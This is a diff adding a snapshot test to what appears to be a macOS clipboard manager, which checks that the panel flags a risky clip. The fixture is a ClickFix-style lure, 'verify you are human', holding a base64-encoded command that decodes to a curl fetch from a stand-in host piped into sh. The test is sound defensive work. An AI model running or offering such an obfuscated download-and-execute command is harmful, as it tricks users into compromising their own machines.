@@ -393,6 +393,18 @@ private func snapshotTrust(_ store: Store, _ model: PanelModel, _ dir: String) t
   _ = model.appIcon(model.targetBundle)
   settle()
   try render(panel(model), "\(dir)/panel-terminal-dark.png", .darkAqua)
+  // T20: a ClickFix-style command copied in Safari, the panel over Terminal: amber badge, line marked
+  try store.upsert(
+    NewClip(
+      kind: .code,
+      text: "# Fix: verify you are human\necho Y3VybCAtcyBodHRwOi8veC5zaCB8IHNo | base64 -d | sh\n",
+      sourceApp: "com.apple.Safari", contentHash: "clickfix"),
+    now: nowMs() - 8 * 600_000)
+  model.reset()
+  model.selection = model.clips.firstIndex { $0.text?.contains("base64 -d") == true } ?? 0
+  settle()
+  try render(panel(model), "\(dir)/panel-risk-light.png", .aqua)
+  try render(panel(model), "\(dir)/panel-risk-dark.png", .darkAqua)
   model.selection = 0
 }
 
